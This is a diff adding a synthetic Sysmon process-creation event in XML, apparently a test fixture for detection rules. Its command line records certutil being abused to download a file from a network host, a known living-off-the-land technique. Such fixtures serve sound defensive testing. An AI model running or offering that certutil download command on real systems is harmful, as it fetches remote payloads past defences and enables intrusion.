@@ -1,0 +1,28 @@
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"/>
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <TimeCreated SystemTime="2026-11-11T09:28:00.5000000Z"/>
+    <EventRecordID>2001</EventRecordID>
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>WORKSTATION-01.corp.example.local</Computer>
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2026-11-11 09:28:00.500</Data>
+    <Data Name="ProcessGuid">{00000000-0000-0000-0000-000000000001}</Data>
+    <Data Name="ProcessId">4112</Data>
+    <Data Name="Image">C:\Windows\System32\cmd.exe</Data>
+    <Data Name="OriginalFileName">Cmd.Exe</Data>
+    <Data Name="CommandLine">cmd.exe /c certutil -urlcache -split -f http://198.51.100.42/test.bin</Data>
+    <Data Name="CurrentDirectory">C:\Users\bob.analyst</Data>
+    <Data Name="User">CORP\bob.analyst</Data>
+    <Data Name="Hashes">SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{00000000-0000-0000-0000-000000000002}</Data>
+    <Data Name="ParentProcessId">1800</Data>
+    <Data Name="ParentImage">C:\Windows\explorer.exe</Data>
+    <Data Name="ParentCommandLine">C:\Windows\Explorer.EXE</Data>
+    <Data Name="ParentUser">CORP\bob.analyst</Data>
+  </EventData>
+</Event>
